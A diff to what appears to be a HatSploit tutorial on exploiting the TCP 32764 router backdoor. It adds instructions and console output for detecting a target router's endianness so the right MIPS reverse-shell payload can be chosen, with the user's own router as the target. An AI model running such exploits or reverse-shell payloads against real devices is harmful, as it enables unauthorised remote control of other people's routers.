@@ -39,6 +39,19 @@ Payload Options (linux/mipsbe/shell_reverse_tcp):
 
 The module has `linux/mipsbe/shell_reverse_tcp` payload pre-configured, so we do not need to set up it manually. Now we need to set our target, for me, it will be my home router - `192.168.2.1`.
 
+Also we need to check target's endian, `little` - means `le` at the end of payload's platform, `big` - means `be` at the and of payload's platform. For example, for platform with `big` endian we use `linux/mipsbe/shell_reverse_tcp`, but for platform with `little` endian we use `linux/mipsle/shell_reverse_tcp`. Pretty easy!
+
+HatSploit's module `exploit/linux/multi/32764_code_execution` has command for this purpose - `get_endian`.
+
+```
+(hsf: exploit: TCP 32764 Backdoor Remote Code Execution)> get_endian 192.168.2.1
+[*] Detecting endian
+[I] Endian detected: big
+(hsf: exploit: TCP 32764 Backdoor Remote Code Execution)>
+```
+
+So, my router has platform with `big` endian, so I should use `linux/mipsbe/shell_reverse_tcp`.
+
 ```
 (hsf: exploit: TCP 32764 Backdoor Remote Code Execution)> set rhost 192.168.2.1
 [i] RHOST ==> 192.168.2.1
